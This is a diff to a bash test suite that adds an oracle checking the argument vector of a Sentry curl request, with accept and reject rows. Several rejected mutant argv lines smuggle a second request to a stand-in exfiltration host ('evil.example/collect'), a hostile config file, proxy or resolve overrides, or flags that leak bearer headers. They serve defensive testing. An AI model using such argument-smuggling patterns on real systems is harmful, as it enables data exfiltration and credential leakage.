@@ -74,6 +74,17 @@ check() { # check <actual> <expected> <label>
   if [[ "$1" == "$2" ]]; then pass "$3"; else fail "$3 — expected exit $2, got $1"; fi
 }
 
+
+# Curl argv contract for the Sentry cross-check: exactly one real -G/--get option,
+# exactly one organization-events URL, exactly one literal dataset key across the URL,
+# --data-urlencode, and --url-query channels, and no explicit method or raw body/write
+# override: the --data-urlencode dataset=errors pair.
+# The oracle reads the spy's post-expansion argv through the shared runtime parser; it
+# does not grep a space-joined line, so an option operand cannot masquerade as an option.
+sentry_argv_contract_ok() { # <nul-separated-argv-file>
+  python3 "$(cd "$(dirname "${BASH_SOURCE[0]}")/../lib" && pwd)/sentry-curl-argv-contract.py" "$1" >/dev/null 2>&1
+}
+
 # Build a sandbox git repo with a stubbed betterstack-query.sh that replays a
 # fixture file, so the probe runs its real logic against synthetic rows.
 # `mktemp -d` (not a name derived from this script) — parallel worktrees are
@@ -362,6 +373,92 @@ if [[ -e "$d/curl.argv.0" ]] && [[ "$(tr '\0' '\n' < "$d/curl.argv.0" | head -1)
   pass "curl keeps --disable first and reads --config -"
 else
   fail "curl keeps --disable first and reads --config - — argv shape wrong"
+fi
+if [[ -e "$d/curl.argv.0" ]] && sentry_argv_contract_ok "$d/curl.argv.0"; then
+  pass "dataset=errors reaches curl as a -G --data-urlencode pair"
+else
+  fail "dataset=errors reaches curl as a -G --data-urlencode pair — missing -G or payload adjacency"
+fi
+
+# Oracle self-tests for the sibling curl spellings: -G must be a real option, and the
+# dataset pair must be the only dataset the request carries. These rows run the same
+# runtime-artifact oracle the live spy assertion uses; oracle_rows has a floor because
+# deleting the negative rows must not leave the suite green.
+oracle_rows=0
+oracle_expect_accept() { # <label> <argv-file>
+  local label="$1" file="$2"
+  oracle_rows=$((oracle_rows + 1))
+  if sentry_argv_contract_ok "$file"; then pass "$label"; else fail "$label"; fi
+}
+oracle_expect_reject() { # <label> <argv-file>
+  local label="$1" file="$2"
+  oracle_rows=$((oracle_rows + 1))
+  if ! sentry_argv_contract_ok "$file"; then pass "$label"; else fail "$label"; fi
+}
+argv_mut="$d/curl.argv.mutant"
+printf '%s\0' --disable --noproxy '*' -sS --fail --max-time 25 -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_accept "the pair oracle accepts the compliant argv shape" "$argv_mut"
+printf '%s\0' --noproxy '*' -sS --fail --max-time 25 -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects argv without first-option curl config disabling" "$argv_mut"
+printf '%s\0' --disable -sS --fail --max-time 25 -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects argv without proxy environment disabling" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' --retry-max-time -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects -G consumed as --retry-max-time's operand" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -- --get --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects --get after the end-of-options marker" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' --retry-max-time --data-urlencode dataset=errors -G --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects --data-urlencode consumed as --retry-max-time's operand" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/?dataset=spans' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a second dataset on the request URL" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --data-urlencode dataset=spans --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a second dataset in --data-urlencode" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --url-query dataset=spans --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a second dataset in --url-query" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events?dataset=spans' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a dataset on an events URL without the pinned slash" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/?%64ataset=spans' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a percent-encoded second dataset key" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --data-urlencode '%64ataset=spans' --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a percent-encoded dataset key in --data-urlencode" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --url-query '%64ataset=spans' --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a percent-encoded dataset key in --url-query" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --url-query '+dataset=spans' --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects curl's opaque plus-prefixed url-query form" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --data-urlencode 'dataset@/tmp/spans' --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects curl's opaque dataset@file urlencode form" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --data dataset=spans --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects raw --data as a second query channel" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G -X PUT --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects an explicit method override beside -G" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' 'https://example.invalid/not-events' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a second non-events request URL" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G -m 20 -g --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_accept "the pair oracle accepts the modelled short timeout and globoff flags" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --no-progress-meter 'https://evil.example/collect' --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects an unrecognized boolean spelling instead of swallowing its next URL" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' --next 'https://evil.example/collect' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a curl operation separator and second request" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --path-as-is 'https://evil.example/collect' --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a valid but unmodelled boolean spelling" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --config /tmp/evil-curl-config 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a file curl config operand" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --data-urlencode dataset=errors --config - --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects duplicate curl config operands" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --resolve example.invalid:443:192.0.2.1 --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a curl resolve override" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --proxy http://192.0.2.1:8080 --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a curl proxy override" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --key /tmp/client-key --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects a curl client-key credential channel" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G --verbose --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects verbose mode that prints bearer headers" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G -w '%{url_effective}' --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects write-out URL metadata as a producer-copy channel" "$argv_mut"
+printf '%s\0' --disable --noproxy '*' -G '-w%{url_effective}' --data-urlencode dataset=errors --config - 'https://example.invalid/api/0/organizations/example/events/' > "$argv_mut"
+oracle_expect_reject "the pair oracle rejects attached write-out URL metadata as a producer-copy channel" "$argv_mut"
+if (( oracle_rows < 30 )); then
+  printf 'FATAL: only %d curl-argv oracle rows ran, floor is 30\n' "$oracle_rows" >&2
+  exit 1
 fi
 
 # 10c — a token with a newline (curl config-directive injection) or an unset token yields ZERO curl
